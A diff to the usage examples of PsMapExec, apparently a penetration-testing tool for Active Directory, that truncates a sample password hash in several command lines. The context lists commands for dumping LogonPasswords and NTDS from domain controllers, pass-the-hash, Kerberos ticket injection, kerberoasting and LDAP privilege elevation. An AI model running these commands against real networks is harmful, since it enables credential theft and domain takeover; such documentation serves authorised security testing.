@@ -20,7 +20,7 @@ Below are some command examples which can be used. Generally, most methods can b
 # SMB
 PsMapExec SMB -Targets "ALL" -Username "user" -Password "Pass" -Command "ipconfig" -Domain "security.local"
 PsMapExec SMB -Targets "Workstations" -Username "user" -Password "Pass" -Module "LogonPasswords" -ShowOutput
-PsMapExec SMB -Targets "DC01.Security.local" -Username "user" -Hash "8846F7EAEE8FB117AD06BDD830B7586C" -Module "KerbDump" -ShowOutput
+PsMapExec SMB -Targets "DC01.Security.local" -Username "user" -Hash "8846F7EAEE8..."" -Module "KerbDump" -ShowOutput
 PsMapExec SMB -Targets "10.10.10.0/24" -Ticket "doIFmjCCBZagAwIBBaEDAgEWooIE..." 
 
 # WMI
@@ -31,14 +31,14 @@ PsMapExec WMI -Targets "WKSTN0*" -Ticket "doIFmjCCBZagAwIBBaEDAgEWooIE..." -Doma
 # WinRM
 PsMapExec WinRM -Targets "ALL" -Username "user" -Password "Pass" -Command "ipconfig"
 PsMapExec WinRM -Targets "C:\scope.txt" -Ticket "doIFmjCCBZagAwIBBaEDAgEWooIE..." -Domain "security.local"
-PsMapExec WinRM -Targets "DC01.Security.local" -Username "user" -Hash "8846F7EAEE8FB117AD06BDD830B7586C" -Module "NTDS" -ShowOutput
+PsMapExec WinRM -Targets "DC01.Security.local" -Username "user" -Hash "8846F7EAEE8..." -Module "NTDS" -ShowOutput
 
 # LDAP/S
 PsMapExec LDAP -Targets "DCs" -Username "user" -Password "Pass"
 PsMapExec LDAP -Targets "DC1" -Username "user" -Password "Pass" -module "whoami"
 PsMapExec LDAP -Targets "DC1" -Ticket "doIFmjCCBZagAwIBBaEDAgEWooIE..." -Module "AddComputer" -Domain "security.local"
 PsMapExec LDAP -Targets "DC1" -Username "user" -Password "Pass" -Module Elevate -TargetDN "CN=Mendez,CN=Users,DC=SECURITY,DC=LOCAL"
-PsMapExec LDAP -Targets "DC1" -Username "user" -Hash "8846F7EAEE8FB117AD06BDD830B7586C" -Module "timeroast" -ShowOutput
+PsMapExec LDAP -Targets "DC1" -Username "user" -Hash "8846F7EAEE8..." -Module "timeroast" -ShowOutput
 
 # Kerberoast stuff
 PsMapExec kerberoast -Domain "dev.security.local" -ShowOutput 
@@ -59,7 +59,7 @@ PsMapExec GenRelayList -Targets "Servers" -Domain "Security.local"
 # Inject Kerberos tickets into current session
 PsMapExec Inject -Ticket "doIhsj..."
 PsMapExec Inject -Ticket "C:\ticket.txt"
-PsMapExec Inject -Username "user" -Hash "8846F7EAEE8FB117AD06BDD830B7586C" -Domain "security.local"
+PsMapExec Inject -Username "user" -Hash "8846F7EAEE8..." -Domain "security.local"
 PsMapExec Inject -Username "user" -Password "password" -Domain "security.local"
 
 # IPMI hashes
